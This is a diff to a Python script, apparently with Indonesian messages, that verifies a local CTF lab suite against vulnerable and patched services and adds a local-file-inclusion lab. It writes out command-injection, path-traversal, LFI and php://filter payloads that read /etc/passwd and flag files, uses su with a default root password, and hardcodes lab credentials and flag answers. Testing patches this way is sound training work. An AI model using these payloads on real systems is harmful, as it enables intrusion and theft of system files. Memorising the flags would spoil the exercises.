@@ -14,6 +14,7 @@ import hashlib
 import hmac
 import html
 import json
+import os
 import pathlib
 import re
 import socket
@@ -30,9 +31,17 @@ VULN = {1: "http://127.0.0.1:8001", 2: "http://127.0.0.1:8002",
 PATCHED = {1: "http://127.0.0.1:8011", 2: "http://127.0.0.1:8002",
            3: "http://127.0.0.1:8013", 4: "http://127.0.0.1:8014",
            6: "http://127.0.0.1:8016"}
+LAB1_FLAG = "b067c374-81f7-4b1f-b05b-7d884260355d"
+LAB2_FLAG = "56b9ede8-8632-4e3b-86e8-3f4ac0bffca6"
+LAB3_LOG_DIR = (pathlib.Path(__file__).resolve().parent.parent
+                / "labs/03-idor-traversal/vulnerable/logs")
+LAB3_TRAVERSAL = "/admin/logs?file=" + urllib.parse.quote(
+    os.path.relpath("/etc/passwd", LAB3_LOG_DIR), safe="")
 LAB5_VULN = ("127.0.0.1", 8023)
 LAB5_PATCHED = ("127.0.0.1", 8024)
 LAB5_ADMIN_PASS = "L4b05-Hard3n3d-Str0ng!"
+LAB5_FLAG_USER = "db246410-8d12-45b4-a401-5aec7ab3c102"
+LAB5_FLAG_ROOT = "457e926a-e26d-48c7-b94d-d0eb3481f7cd"
 LAB6_SSH_VULN = ("127.0.0.1", 8022)
 LAB6_SSH_PATCHED = ("127.0.0.1", 8026)
 LAB6_SSH_USER = "ctf"
@@ -40,8 +49,8 @@ LAB6_SSH_PASS = "Alpwn3d_Ctf_2026"
 LAB6_ROOT_USER = "pwnroot"
 LAB6_ROOT_PASS = "Pwn3d-Alpwned!"
 LAB6_ROOT_HASH = "$5$c4tKl98TUx2IfX56$Ky9QbyVslv9fffqyDRQlc2lSxPxOgsNmBYGv6u2mOz1"
-LAB6_FLAG_USER = "FLAG{alpwned_sqli_ssh_credential_leak_to_user_7c4e1a92}"
-LAB6_FLAG_ROOT = "FLAG{alpwned_passwd_race_to_root_3f9b6d10}"
+LAB6_FLAG_USER = "a2119830-e1fd-4b72-9e8a-e94892e54276"
+LAB6_FLAG_ROOT = "27aec492-0b17-4269-97f9-a38051c449e2"
 
 LAB7_VULN = ("127.0.0.1", 8027)
 LAB7_PATCHED = ("127.0.0.1", 8028)
@@ -52,6 +61,10 @@ LAB7_STATE = LAB7_STATE_DIR + "/terraform.tfstate"
 LAB7_BACKUP = LAB7_STATE_DIR + "/terraform.tfstate.backup"
 LAB7_LIVE_PASSWORD = "Pr0d-DB-M4st3r-7c4e1a92"
 LAB7_OLD_PASSWORD = "Pr0d-DB-0ld-3f9b6d10"
+
+LAB8_VULN = "http://127.0.0.1:8008"
+LAB8_PATCHED = "http://127.0.0.1:8018"
+LAB8_FLAG = "808b6a21-6b30-453d-aeb7-e63b035a4a6b"
 
 GREEN, RED, DIM, RESET = "\033[32m", "\033[31m", "\033[2m", "\033[0m"
 results = []
@@ -101,11 +114,11 @@ def lab1():
         return
     payload = "hello; cat flag.txt #"
     code, body, _ = req(VULN[1] + "/index.php", {"inputText": payload})
-    check("vulnerable: exploit berhasil ambil flag", "FLAG{" in body,
-          body[body.find("FLAG{") : body.find("FLAG{") + 30] if "FLAG{" in body else "no flag")
+    check("vulnerable: exploit berhasil ambil flag", LAB1_FLAG in body,
+          LAB1_FLAG if LAB1_FLAG in body else "no flag")
 
     code, body, _ = req(PATCHED[1] + "/index.php", {"inputText": payload})
-    leaked = "FLAG{" in body or "uid=" in body
+    leaked = LAB1_FLAG in body or "uid=" in body
     check("patched: exploit ditolak", not leaked, f"HTTP {code}")
     check("patched: hash tetap dihitung", len(body) > 0 and code == 200)
 
@@ -122,7 +135,7 @@ def lab2():
         check("vulnerable: flag ada di source", "FLAG_CODES" in src)
         codes = src.split("FLAG_CODES = '")[1].split("'")[0]
         flag = "".join(chr(int(n)) for n in codes.split(","))
-        check("vulnerable: flag bisa di-decode offline", flag.startswith("FLAG{"), flag)
+        check("vulnerable: flag bisa di-decode offline", flag == LAB2_FLAG, flag)
 
     if not alive(PATCHED[2]):
         print(f"  {DIM}skip: {VULN[2]} tidak jalan{RESET}")
@@ -131,7 +144,7 @@ def lab2():
     ck = get_cookie(hdrs)
     check("patched: login benar -> 303", code == 303, f"HTTP {code}")
     code, body, _ = req(PATCHED[2] + "/dashboard", cookie=ck)
-    check("patched: flag hanya setelah login", "FLAG{" in body)
+    check("patched: flag hanya setelah login", LAB2_FLAG in body)
     code, body, _ = req(PATCHED[2] + "/dashboard")
     check("patched: tanpa sesi -> 403", code == 403, f"HTTP {code}")
     code, _, _ = req(PATCHED[2] + "/login", {"user": "admin", "pass": "salah"})
@@ -168,8 +181,7 @@ def lab3():
         check("vulnerable: login sebagai admin", code == 303, f"HTTP {code}")
         code, body, _ = req(VULN[3] + "/admin/", cookie=admin_ck)
         check("vulnerable: panel admin terbuka", code == 200 and "log_viewer" in body)
-        trav = "/admin/logs?file=" + urllib.parse.quote("../../../../../../etc/passwd", safe="")
-        code, body, _ = req(VULN[3] + trav, cookie=admin_ck)
+        code, body, _ = req(VULN[3] + LAB3_TRAVERSAL, cookie=admin_ck)
         check("vulnerable: path traversal berhasil", code == 200 and "root:x:0:0" in body, f"HTTP {code}")
 
     # --- patched ---
@@ -187,8 +199,7 @@ def lab3():
 
     code, _, hdrs = req(PATCHED[3] + "/login", {"username": "admin", "password": "Cl3arD3sk_Adm1n_2026"})
     ack = get_cookie(hdrs)
-    trav = "/admin/logs?file=" + urllib.parse.quote("../../../../../../etc/passwd", safe="")
-    code, body, _ = req(PATCHED[3] + trav, cookie=ack)
+    code, body, _ = req(PATCHED[3] + LAB3_TRAVERSAL, cookie=ack)
     check("patched: traversal diblok", code == 400, f"HTTP {code}")
     code, body, _ = req(PATCHED[3] + "/admin/logs?file=app.log", cookie=ack)
     check("patched: log normal tetap jalan", code == 200, f"HTTP {code}")
@@ -474,22 +485,22 @@ def lab5():
 
         if c:
             out = _telnet_run(c, "cat /home/user/flag-user.txt", "$ ")
-            fu = out.split("FLAG{")[1].split("}")[0] if "FLAG{" in out else ""
             check("vulnerable: flag user terbaca di /home/user/flag-user.txt",
-                  "FLAG{" in out, f"FLAG{{{fu}}}" if fu else "no flag")
+                  LAB5_FLAG_USER in out,
+                  LAB5_FLAG_USER if LAB5_FLAG_USER in out else "no flag")
 
             out = _telnet_run(c, "cat /root/flag-root-lab05.txt 2>/dev/null", "$ ")
             check("vulnerable: user biasa tidak bisa baca flag root",
-                  "FLAG{" not in out)
+                  LAB5_FLAG_ROOT not in out)
 
             ok_su, _ = _telnet_su(c, "root", "$ ", "# ")
             check("vulnerable: su root menerima password default 'root'", ok_su)
 
             if ok_su:
                 out = _telnet_run(c, "cat /root/flag-root-lab05.txt", "# ")
-                fr = out.split("FLAG{")[1].split("}")[0] if "FLAG{" in out else ""
                 check("vulnerable: flag root terbaca setelah su root",
-                      "FLAG{" in out, f"FLAG{{{fr}}}" if fr else "no flag")
+                      LAB5_FLAG_ROOT in out,
+                      LAB5_FLAG_ROOT if LAB5_FLAG_ROOT in out else "no flag")
 
                 out = _telnet_run(c, 'find / -type f -name "flag*" 2>/dev/null', "# ")
                 both = ("/home/user/flag-user.txt" in out
@@ -537,7 +548,8 @@ def lab5():
         out2 = _telnet_run(c, "cat /root/flag-root-lab05.txt", "$ ")
         combined = out1 + out2
         check("patched: admin tidak bisa baca flag user maupun root",
-              "FLAG{" not in combined and "Permission denied" in combined)
+              LAB5_FLAG_USER not in combined and LAB5_FLAG_ROOT not in combined
+              and "Permission denied" in combined)
         c.close()
     else:
         check("patched: su root dengan password 'root' ditolak", False,
@@ -577,8 +589,13 @@ def _tcp_alive(host, port):
         return False
 
 
+_UUID_RE = re.compile(
+    r"[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{12}"
+)
+
+
 def _flag_preview(text):
-    m = re.search(r"FLAG\{[^}\r\n]*\}", text)
+    m = _UUID_RE.search(text)
     return m.group(0) if m else "no flag"
 
 
@@ -983,12 +1000,70 @@ def lab7():
           "(sensitive value)" in out and LAB7_LIVE_PASSWORD not in out)
 
 
+# ---------------------------------------------------------------- LAB 8
+def lab8():
+    print("\nLAB 8 — Include Me (LFI)")
+
+    def lfi(base, page):
+        return req(base + "/index.php?page=" + urllib.parse.quote(page, safe="/"))
+
+    # --- vulnerable ---
+    if not alive(LAB8_VULN):
+        print(f"  {DIM}skip: {LAB8_VULN} tidak jalan{RESET}")
+    else:
+        code, body, _ = lfi(LAB8_VULN, "home.html")
+        check("vulnerable: halaman Home normal terbuka",
+              code == 200 and "Clear notes for small teams" in body, f"HTTP {code}")
+
+        code, body, _ = lfi(LAB8_VULN, "test123.html")
+        reveals = ("Warning" in body and "include(" in body
+                   and "Failed to open stream" in body)
+        check("vulnerable: warning include() membocorkan LFI", reveals, f"HTTP {code}")
+
+        code, body, _ = lfi(LAB8_VULN, "/etc/passwd")
+        check("vulnerable: LFI baca /etc/passwd (rootfs lab)",
+              code == 200 and "root:x:0:0" in body
+              and "lumen:x:1000:1000" in body, f"HTTP {code}")
+
+        code, body, _ = lfi(LAB8_VULN, "/flag.txt")
+        check("vulnerable: LFI baca /flag.txt -> flag",
+              code == 200 and LAB8_FLAG in body,
+              LAB8_FLAG if LAB8_FLAG in body else "no flag")
+
+        code, body, _ = req(LAB8_VULN + "/flag.txt")
+        check("vulnerable: /flag.txt tidak bisa diakses langsung via HTTP",
+              LAB8_FLAG not in body, f"HTTP {code}")
+
+    # --- patched ---
+    if not alive(LAB8_PATCHED):
+        print(f"  {DIM}skip: {LAB8_PATCHED} tidak jalan{RESET}")
+        return
+
+    code, body, _ = lfi(LAB8_PATCHED, "home.html")
+    check("patched: halaman Home normal tetap terbuka",
+          code == 200 and "Clear notes for small teams" in body, f"HTTP {code}")
+
+    for label, payload in [
+        ("/flag.txt", "/flag.txt"),
+        ("/etc/passwd", "/etc/passwd"),
+        ("traversal ../rootfs/flag.txt", "../rootfs/flag.txt"),
+        ("php://filter source disclosure",
+         "php://filter/convert.base64-encode/resource=index.php"),
+        ("halaman tak dikenal", "test123.html"),
+    ]:
+        code, body, _ = lfi(LAB8_PATCHED, payload)
+        blocked = (code in (400, 404) and LAB8_FLAG not in body
+                   and "root:x:0:0" not in body
+                   and "Warning" not in body and "Failed to open stream" not in body)
+        check(f"patched: {label} ditolak (allowlist)", blocked, f"HTTP {code}")
+
+
 def main():
-    which = [int(a) for a in sys.argv[1:]] or [1, 2, 3, 4, 5, 6, 7]
+    which = [int(a) for a in sys.argv[1:]] or [1, 2, 3, 4, 5, 6, 7, 8]
     print("Verifikasi lab cyber-ctf" + "\n" + "=" * 52)
     t0 = time.time()
     for n in which:
-        {1: lab1, 2: lab2, 3: lab3, 4: lab4, 5: lab5, 6: lab6, 7: lab7}[n]()
+        {1: lab1, 2: lab2, 3: lab3, 4: lab4, 5: lab5, 6: lab6, 7: lab7, 8: lab8}[n]()
     ok = sum(1 for _, o in results if o)
     tot = len(results)
     print("\n" + "=" * 52)
